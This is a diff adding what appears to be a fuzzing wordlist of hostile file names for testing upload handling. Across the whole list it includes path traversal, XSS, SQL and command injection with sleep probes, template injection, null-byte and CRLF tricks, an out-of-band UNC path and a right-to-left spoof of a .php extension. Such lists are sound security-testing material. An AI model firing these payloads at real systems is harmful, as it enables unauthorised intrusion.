@@ -1,0 +1,51 @@
+../test.txt
+../../test.txt
+../../../test.txt
+..%2ftest.txt
+..%2f..%2ftest.txt
+%2e%2e%2ftest.txt
+%2e%2e/%2e%2e/test.txt
+..%252ftest.txt
+....//test.txt
+....//....//test.txt
+..\test.txt
+..\..\test.txt
+..%5ctest.txt
+/etc/test.txt
+C:\test.txt
+\\COLLABORATOR\share\test.txt
+"><img src=x onerror=alert(document.domain)>.jpg
+<svg onload=alert(document.domain)>.jpg
+'"><script>alert(document.domain)</script>.jpg
+javascript:alert(document.domain).jpg
+test'.jpg
+test".jpg
+test' OR '1'='1.jpg
+test';--.jpg
+test`.jpg
+test;sleep 5;.jpg
+test$(sleep 5).jpg
+test|sleep 5|.jpg
+test%0asleep 5.jpg
+{{7*7}}.jpg
+${7*7}.jpg
+<%= 7*7 %>.jpg
+test%00.jpg
+test%0d%0aX-Injected: 1.jpg
+test.jpg%00.php
+.jpg
+.
+..
+...
+CON.jpg
+NUL.jpg
+AUX.jpg
+COM1.jpg
+LPT1.jpg
+test .jpg
+test.jpg
+tést.jpg
+テスト.jpg
+test‮gpj.php
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.jpg
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA.php.jpg
